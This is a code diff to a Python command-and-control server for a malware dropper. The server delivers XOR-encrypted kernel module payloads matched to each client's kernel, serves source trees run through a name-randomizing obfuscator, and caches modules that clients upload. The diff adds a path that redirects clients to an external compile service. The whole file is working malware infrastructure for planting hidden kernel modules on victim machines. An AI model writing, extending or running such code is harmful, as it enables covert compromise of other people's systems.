@@ -2,7 +2,7 @@
 """Dropper C2 server — stdlib only, no deps.
 
 Endpoints:
-  POST /hello      — client info -> strategy (cached-blob | build-then-upload)
+  POST /hello      — client info -> strategy (compile-service | cached-blob | build-then-upload)
   GET  /blob/<k>   — XOR'd ko blob (16B key || payload) for kernel k (cache hit)
   POST /src        — obfuscated source tarball request (per-request random seed)
   POST /cache/<k>  — client uploads built .ko -> server XORs + caches it
@@ -37,6 +37,7 @@ SRC_REPO = os.environ.get("SRC_REPO", os.path.dirname(ROOT))
 OBFUSCATOR = os.path.join(SRC_REPO, "obfuscator", "name_randomizer.py")
 OPSLOG = os.path.join(ROOT, "ops.log")
 WEBHOOK = os.environ.get("WEBHOOK_URL", "")
+CS_URL = os.environ.get("CS_URL", "").rstrip("/")
 
 os.makedirs(CACHE, exist_ok=True)
 
@@ -179,9 +180,17 @@ class Handler(BaseHTTPRequestHandler):
             except ValueError:
                 return self._send(400, {"err": "bad kernel string"})
             hit = os.path.exists(os.path.join(cd, "orig.ko.enc"))
-            strategy = "cached-blob" if hit else "build-then-upload"
+            if CS_URL:
+                # The compile service is the only path allowed to release a
+                # module: it builds and runs the GitHub Actions feature gate.
+                strategy = "compile-service"
+            else:
+                strategy = "cached-blob" if hit else "build-then-upload"
             log_op("hello", {"info": info, "strategy": strategy})
-            return self._send(200, {"strategy": strategy, "kernel": kver})
+            out = {"strategy": strategy, "kernel": kver}
+            if CS_URL:
+                out["compile_service"] = CS_URL
+            return self._send(200, out)
 
         if p.startswith("/cache/"):
             kver = p.split("/", 2)[2]
